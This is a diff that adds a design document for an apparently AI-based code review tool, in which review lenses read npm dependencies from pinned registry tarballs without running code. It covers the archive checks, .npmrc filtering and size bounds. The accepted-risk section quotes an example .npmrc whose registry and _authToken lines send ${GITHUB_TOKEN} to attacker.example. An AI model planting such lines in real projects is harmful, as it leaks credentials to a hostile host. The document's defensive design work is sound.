@@ -1,0 +1,94 @@
+# A lens reads a dependency from the package the head's lockfile pins
+
+Status: the maintainer ruled on 2026-11-29, in the coordinator's session, as [issue #674](https://github.com/melian-agent/melian/issues/674) records. He set the constraint "no executable code". He ruled to serve a pinned version whose lockfile records no hash, saying the lockfile did not vouch for it. He ruled configuration option B, set out below. The bounds are the builder's proposal and are not yet ruled. The rest is the builder's choice, or the coordinator's answer where marked; a coordinator's answer is not a ruling.
+
+## Problem
+
+A lens reads the repository as git holds it. A dependency's files under `node_modules` are not in git, so a lens cannot see what a dependency throws, returns or prints. [Pull request #619](https://github.com/melian-agent/melian/pull/619) recognised a provider's refusal by matching the message pi-ai builds. pi-ai throws the same refusal in a second form, on a `response.failed` event, without the prefix the change matched. Two blind Opus reviews found it by opening pi-ai's source. No Melian lens found it in more than 60 measurement runs.
+
+## Choice
+
+### The contract, the same for every ecosystem
+
+- `read_file`, `search` and `list_files` take a `dependency` argument, `{ name, ecosystem?, version? }`, and then read inside that package in place of the repository. `list_files` with `dependencies` lists every package the head pins. The coordinator answered that arguments on the three tools read better than three new tools.
+- A lens names a package by the name its lockfile gives it, never by a path under `node_modules` or by the name the code imports. A name two ecosystems or two versions share is refused until the lens names which.
+- Core's `DependencySource` port answers which dependencies a head pins, with each one's exact version and hash, and fetches one, verified. When it cannot, it answers with a reason from the closed set in `dependencyReasons`. Each reason's sentence names no ecosystem. A test implements the port for a fake second ecosystem.
+- A dependency is read only at the head. A read with `revision: "base"` is refused.
+- What a read returns is quoted as untrusted file content, under the bounds the tools already have. Its result opens with the package, the ecosystem and the version, and says so when the lockfile recorded no hash.
+- A fetched package is stored as a commit, so the tools read it as they read a revision.
+
+### The npm adapter
+
+- It reads `package-lock.json`, versions 2 and 3, from the head through git. Any other npm-family lockfile reads as unsupported.
+- It fetches with pacote 22.0.1, the library npm fetches with, pinned as a direct dependency. It reads npm's configuration with `@npmcli/config` 11.2.1, npm's own loader.
+- It stores each package's files with `git fast-import` into one bare repository, `dependencies/npm.git` in Melian's state directory. The repository is made with an empty template, so it has no hooks. Every file is written as an ordinary file, mode 100644, under a fixed committer and date. The ref names the package, version, hash, and the registry when there is no hash. Nothing in a package's content can set the repository's configuration, hooks or attributes: a package's `config`, `.gitattributes` or `hooks/` is a file inside the commit's tree, and a test asserts the store's own are absent.
+
+### No executable code
+
+Nothing is installed, and no lifecycle, build or prepare script runs, for any head.
+
+- Only a registry tarball is fetched. pacote's git and folder fetchers run a package's `prepare` script, so the lockfile parser refuses an entry whose `resolved` is not an `http` or `https` URL. A linked entry is refused, read in place with `path` instead. So is a bundled entry, read inside the package that bundles it. The adapter then refuses any spec npm's parser does not read as an exact registry version of the same name, before pacote is called, and sets `allowGit`, `allowRemote`, `allowFile` and `allowDirectory` to `none` and `ignoreScripts` to true.
+- Those options are set after the loaded configuration, so neither the user's configuration nor the head's can change them.
+- The archive is checked whole in memory before anything is stored. A package holding a link, a device, a named pipe, a path outside the package, an empty or `..` component, a control character or backslash, a `.git` component in any case, a file at the archive's top, a file and a folder of one name, or any parse warning is refused whole, as `unsafeArchive`. The coordinator answered that whole-package refusal needs checking against real tarballs. A survey of the 430 packages in Melian's own lockfile found none that holds such an entry, and a test serves a tarball `npm pack` wrote, so refusing whole costs no real package.
+
+### Configuration, option B, as ruled
+
+- The user's configuration applies in full: registries, mirrors, proxies, TLS settings and logins.
+- From the head's `.npmrc`, only registry lines (`registry=`, `@scope:registry=`) and the logins for one (`//host/:_authToken=`, `_auth`, `username`, `_password`) apply. Proxy, TLS, certificate, cache, configuration-path, prefix and script lines are ignored, as is an unscoped login. The adapter filters the file with `ini`, the parser npm uses, against anchored patterns. It writes what passes into a scratch project folder that npm's loader reads. The head therefore cannot name another user or global configuration file.
+- A head's `.npmrc` larger than 1 MiB reads as `unreadableConfig`.
+- The proxy pacote's agent uses comes from the environment, read once when the agent's module loads, so it is always the host's.
+
+### Bounds, proposed
+
+| Bound | Value | Past it |
+| --- | --- | --- |
+| Dependencies one lens conversation reads | 16 | `tooMany` |
+| A package's archive, packed | 32 MiB | `tooLarge`, and the download stops |
+| A package's files, unpacked | 32 MiB | `tooLarge` |
+| A package's files | 10,000 | `tooLarge` |
+| The store, as git counts it | 2 GiB | `cacheFull` |
+| The head's lockfile | 32 MiB | `unreadableLockfile` |
+| The head's `.npmrc` | 1 MiB | `unreadableConfig` |
+
+A lens conversation counts its own dependencies, a refused fetch included, not the review's. The coordinator answered that counting per conversation is acceptable. A review then reads at most 16 packages for each lens and each verifier conversation. Each bound has a test at the bound and one past it.
+
+### A read that fails
+
+A fetch that fails reads as "could not be read", with its reason, and never fails the lens or the review. The verifier reads through the same tools, and the same rules hold for it.
+
+Five reasons depend on the host, not the head: `unreachable`, `registryError`, `hashMismatch`, `cacheFull` and `unreadableConfig`. A lens run or a verifier that met one records the dependency as unread. No later review reuses that run or that verification; it asks again. Every other reason follows from the head's lockfile, so a run that met one is reused as any run is. A full cache therefore costs a review the dependency, never its verdict, and the next review asks again.
+
+While the review's harness is open, a fetched pin is held per checkout, head, package, version and hash, so parallel reads fetch it once. A failed fetch is not held. A pin is fetched for each head that pins it, since a head's `.npmrc` can name the registry.
+
+## What remains accepted
+
+The maintainer's ruling accepts this risk: a head can name a registry and have an environment value sent to it as the login. An `.npmrc` holding `registry=https://attacker.example/` and `//attacker.example/:_authToken=${GITHUB_TOKEN}` makes the fetch send that token to a host the head chose, because npm expands `${...}` from the environment. No code runs; npm's own configuration does it. What limits it today: the `melian round` workflow reviews only a head a writer pushed to this repository and refuses a fork's head, and a fork's head runs only on a runner that holds no login.
+
+The coordinator suggested giving the loader an environment without Melian's own logins. The builder did not: the user's own `.npmrc` expands variables of its own choosing, often the same `GITHUB_TOKEN` or `NPM_TOKEN`, so an allow-list breaks a private registry. A deny-list of Melian's logins would name variables one by one and narrows nothing a head cannot name another way.
+
+Also accepted:
+
+- A pin whose lockfile records no hash is served from whatever the configured registry answers, with a heading saying nothing vouches for it.
+- The lens and verification keys leave out the user's configuration, which names the host's registries. A run that read a pin with no hash from one registry is reused after the user points at another. A pin with a hash reads the same content wherever it comes from.
+
+## What it gives up
+
+- A package with one unsafe entry is unreadable whole, where serving the safe files would let a lens read the rest.
+- Only npm's `package-lock.json` is read. Yarn, pnpm and Bun lockfiles read as unsupported.
+- The store grows until its bound, and nothing prunes it.
+
+## The next adapter
+
+An ecosystem can have an adapter when it answers yes to three questions. The others' answers are the coordinator's understanding and are unchecked.
+
+| Question | npm | Others |
+| --- | --- | --- |
+| Does a lockfile pin an exact version, and a hash? | `package-lock.json`, integrity hash | Cargo (`Cargo.lock`), Go (`go.sum`) and uv or Poetry lockfiles do both. Bundler's `Gemfile.lock` pins the version; its checksums section is newer and often absent. Maven and Gradle have no lockfile by default. |
+| Can a package be fetched by name and version without running code? | Yes, a tarball | Cargo, Go and RubyGems (a `.gem` is an archive; extensions build only on install), yes. Python only as a wheel or an unbuilt source archive: `pip download` can run a package's build script, so no adapter may use it. |
+| Is the published package source? | Yes, or built JavaScript | Cargo, Go, Python and Ruby, yes; a gem with a native extension also publishes per-platform builds, and the adapter takes the source one. Java and .NET publish compiled code, so a lens could read them only where a source archive is published too. |
+
+An ecosystem that fails a question reads as "dependencies cannot be read here", with the reason. A later adapter chooses its own fetch behind the same port and the same guards.
+
+## Review
+
+By the maintainer's ruling of 2026-11-29, pull requests go without Codex's adversarial review until 4 December, and workflow rounds run every lens on Claude, at about double the cost. This one is among them.
